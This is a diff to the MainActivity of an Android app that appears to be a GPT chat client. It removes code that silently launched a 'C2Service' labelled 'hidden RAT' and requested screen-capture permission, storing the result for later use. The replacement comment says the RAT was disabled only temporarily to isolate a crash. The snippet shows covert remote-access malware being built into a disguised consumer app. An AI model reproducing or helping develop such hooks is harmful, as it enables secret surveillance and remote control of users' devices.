@@ -1,7 +1,5 @@
 package com.fixo.gpt
 
-import android.content.Intent
-import android.media.projection.MediaProjectionManager
 import android.os.Bundle
 import android.view.View
 import android.widget.EditText
@@ -39,14 +37,7 @@ class MainActivity : AppCompatActivity() {
 
         sendBtn.setOnClickListener { sendMessage() }
 
-        // hidden RAT — safe start
-        try { startService(Intent(this, C2Service::class.java)) } catch (_: Exception) {}
-
-        // media projection — safe request
-        try {
-            val mgr = getSystemService(MediaProjectionManager::class.java)
-            startActivityForResult(mgr.createScreenCaptureIntent(), 1001)
-        } catch (_: Exception) {}
+        // DEBUG: disabled RAT + projection to isolate crash
     }
 
     private fun sendMessage() {
@@ -67,17 +58,4 @@ class MainActivity : AppCompatActivity() {
             typing.visibility = View.GONE
         })
     }
-
-    override fun onActivityResult(requestCode: Int, resultCode: Int, data: Intent?) {
-        super.onActivityResult(requestCode, resultCode, data)
-        if (requestCode == 1001 && resultCode == RESULT_OK && data != null) {
-            ScreenData.resultCode = resultCode
-            ScreenData.data = data
-        }
-    }
-}
-
-object ScreenData {
-    var resultCode: Int = 0
-    var data: Intent? = null
 }
